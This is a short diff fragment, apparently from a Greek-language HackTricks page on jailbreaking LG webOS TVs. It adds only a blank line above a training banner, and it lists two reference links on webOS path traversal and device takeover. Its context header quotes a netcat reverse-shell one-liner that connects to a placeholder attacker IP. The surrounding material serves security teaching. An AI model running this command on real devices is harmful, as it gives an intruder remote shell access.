@@ -75,4 +75,5 @@ cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER-IP> 23231 > /tmp/f
 
 - [1] [Jailbreak webOS για διασκέδαση (μόνο για διασκέδαση)](https://ut.buglloc.com/2025/01/webos-jailbreak/)
 - [2] [LG WebOS TV Path Traversal, Authentication Bypass και Full Device Takeover (SSD Disclosure)](https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/)
+
 {{#include ../../banners/hacktricks-training.md}}
